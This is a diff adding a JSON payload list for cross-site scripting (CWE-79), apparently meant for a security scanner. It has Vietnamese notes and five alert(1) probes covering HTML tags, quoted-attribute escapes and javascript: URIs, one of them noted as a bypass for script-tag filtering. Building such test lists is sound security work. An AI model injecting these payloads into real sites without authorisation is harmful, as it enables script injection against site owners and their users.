@@ -1,0 +1,37 @@
+{
+  "name": "xss",
+  "cwe": "CWE-79",
+  "description": "Payload XSS theo ngữ cảnh chèn: thẻ HTML, thuộc tính, javascript: URI.",
+  "payloads": [
+    {
+      "id": "xss-html-script",
+      "payload": "<script>alert(1)</script>",
+      "context": "html",
+      "note": "Ngữ cảnh thẻ HTML thông thường"
+    },
+    {
+      "id": "xss-html-img",
+      "payload": "<img src=x onerror=alert(1)>",
+      "context": "html",
+      "note": "Không cần thẻ script — dùng được khi bị lọc <script>"
+    },
+    {
+      "id": "xss-attr-double",
+      "payload": "\"><svg onload=alert(1)>",
+      "context": "attribute_double",
+      "note": "Thoát thuộc tính bao bằng nháy kép"
+    },
+    {
+      "id": "xss-attr-single",
+      "payload": "'><img src=x onerror=alert(1)>",
+      "context": "attribute_single",
+      "note": "Thoát thuộc tính bao bằng nháy đơn"
+    },
+    {
+      "id": "xss-js-uri",
+      "payload": "javascript:alert(1)",
+      "context": "href",
+      "note": "Dùng khi payload rơi vào thuộc tính href"
+    }
+  ]
+}
